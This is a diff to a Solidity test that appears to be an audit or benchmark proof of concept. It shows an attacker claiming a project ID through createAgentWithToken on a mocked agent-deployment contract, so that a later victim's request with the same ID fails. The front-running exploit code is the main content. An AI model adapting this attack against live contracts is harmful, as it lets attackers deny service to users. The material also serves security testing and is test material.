@@ -4,48 +4,54 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_205_L09_r1 is ExhibitHarness {
-    function exploit() internal override {
-        address victim = address(0xB0B);
-        address attacker = address(0xA11CE);
-        bytes32 pid = keccak256("frontrun-project");
-        string memory proposal = "proposal";
-        string memory attackerURL = "https://attacker.example";
-        string memory victimURL = "https://victim.example";
+    address constant ATTACKER = address(0xA11CE);
+    address constant VICTIM1 = address(0xB0B1);
+    address constant VICTIM2 = address(0xB0B2);
 
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
-        _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
-
-        _setupPayment(victim);
-
-        // Attacker front-runs with the same projectId and proposal but a different serverURL.
-        vm.prank(attacker);
-        blueprint.createProjectIDAndDeploymentRequest(pid, proposal, attackerURL);
-
-        // Victim's legitimate request should still succeed and pay the fee.
-        uint256 beforeBal = mockToken.balanceOf(victim);
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithToken(bytes32,string,address,string,address)",
-            pid,
-            proposal,
-            address(0),
-            victimURL,
-            address(mockToken)
-        );
-        vm.prank(victim);
-        (bool ok,) = address(blueprint).call(data);
-        assertTrue(ok, "victim request blocked by front-run");
-        assertEq(mockToken.balanceOf(victim), beforeBal - 100e18, "victim fee not paid");
-    }
-
-    function _setupPayment(address victim) private {
+    function _setupPayments() private {
         blueprint.addPaymentAddress(address(mockToken));
         blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        mockToken.mint(victim, 1000e18);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
+
+        address[3] memory users = [ATTACKER, VICTIM1, VICTIM2];
+        for (uint256 i = 0; i < users.length; i++) {
+            mockToken.mint(users[i], 1000e18);
+            vm.prank(users[i]);
+            mockToken.approve(address(blueprint), type(uint256).max);
+        }
+    }
+
+    function exploit() internal override {
+        _impact("token_decimals", 18);
+        _impact("cond_front_run", 1);
+        _setupPayments();
+
+        bytes32 pid1 = bytes32(uint256(1));
+        bytes32 pid2 = bytes32(uint256(2));
+        string memory prop = "proposal";
+        string memory url1 = "https://victim1.example";
+        string memory url2 = "https://victim2.example";
+        string memory urlA = "https://attacker.example";
+
+        bytes memory data1 = abi.encodeWithSignature(
+            "createAgentWithToken(bytes32,string,address,string,address)",
+            pid1, prop, address(0), url1, address(mockToken)
+        );
+        vm.startPrank(VICTIM1);
+        bool okBefore = _probe("createAgentWithToken", address(blueprint), data1);
+        vm.stopPrank();
+        assertTrue(okBefore, "baseline createAgent failed");
+
+        vm.startPrank(ATTACKER);
+        blueprint.createAgentWithToken(pid2, prop, address(0), urlA, address(mockToken));
+        vm.stopPrank();
+
+        bytes memory data2 = abi.encodeWithSignature(
+            "createAgentWithToken(bytes32,string,address,string,address)",
+            pid2, prop, address(0), url2, address(mockToken)
+        );
+        vm.startPrank(VICTIM2);
+        bool okAfter = _probe("createAgentWithToken", address(blueprint), data2);
+        vm.stopPrank();
+        assertFalse(okAfter, "victim2 createAgent succeeded despite front-run");
     }
 }
